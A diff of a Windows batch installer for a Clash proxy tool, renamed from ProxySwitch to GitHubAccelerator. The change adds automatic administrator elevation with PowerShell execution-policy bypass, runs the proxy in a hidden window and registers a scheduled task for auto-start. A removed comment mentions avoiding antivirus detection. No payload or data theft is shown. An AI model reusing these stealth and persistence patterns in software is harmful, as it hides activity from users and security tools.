@@ -1,8 +1,17 @@
 @echo off
-title ProxySwitch Setup
+title GitHubAccelerator Setup
 echo.
+
+REM Check admin rights, auto-elevate if needed
+net session >nul 2>&1
+if %errorlevel% neq 0 (
+    echo Requesting administrator privileges...
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "Start-Process '%~f0' -Verb RunAs"
+    exit /b
+)
+
 echo ========================================
-echo   ProxySwitch Setup
+echo   GitHubAccelerator Setup
 echo ========================================
 echo.
 if not exist "%~dp0manifest.json" (echo [ERR] manifest.json not found & pause & exit /b 1)
@@ -17,7 +26,6 @@ if not exist "%~dp0clash\config.yaml" (
         echo Default config copied
     )
 )
-REM Start Clash
 REM Start Clash hidden
 start "" /min powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "%~dp0start-proxy.ps1"
 echo Waiting for Clash...
@@ -35,13 +43,18 @@ echo Clash running on port 7890
 :next
 
 echo.
-echo [2/3] Auto-start...
+echo [2/3] Auto-start (scheduled task)...
 echo ----------------------------------------
-REM Create startup shortcut (wscript+VBS to avoid AV false positive)
-set "sp=%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\ProxySwitch.lnk"
-if exist "%sp%" del /f /q "%sp%" >nul 2>&1
-powershell.exe -NoProfile -ExecutionPolicy Bypass -File "%~dp0create-shortcut.ps1" -d "%~dp0"
-if exist "%sp%" (echo Startup shortcut created) else (echo [WARN] Failed - right click setup.bat, Run as Admin)
+for /f "tokens=*" %%r in ('powershell.exe -NoProfile -ExecutionPolicy Bypass -File "%~dp0register-task.ps1" -d "%~dp0"') do set result=%%r
+if "%result%"=="OK" (
+    echo Auto-start task registered successfully
+) else (
+    echo [WARN] Scheduled task failed, using Startup shortcut as fallback...
+    set "sp=%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\GitHubAccelerator.lnk"
+    if exist "%sp%" del /f /q "%sp%" >nul 2>&1
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -File "%~dp0create-shortcut.ps1" -d "%~dp0"
+    if exist "%sp%" (echo Startup shortcut created) else (echo [ERR] Both methods failed)
+)
 
 echo.
 echo [3/3] Load Extension
